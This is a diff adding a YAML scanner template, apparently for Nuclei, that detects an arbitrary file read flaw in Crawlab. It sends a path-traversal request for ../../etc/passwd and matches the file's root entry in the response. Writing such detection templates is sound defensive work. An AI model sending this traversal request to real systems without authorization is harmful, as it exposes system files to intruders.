@@ -1,0 +1,24 @@
+id: crawlab-lfi
+info:
+  name: Crawlab - Arbitrary File Read
+  severity: high
+  tags:
+  - crawlab
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/api/file?path=../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: and
+    regex:
+    - 'root:.*:0:0:'
+    - data":"
+    - 'error":'
+  - type: status
+    status:
+    - 200
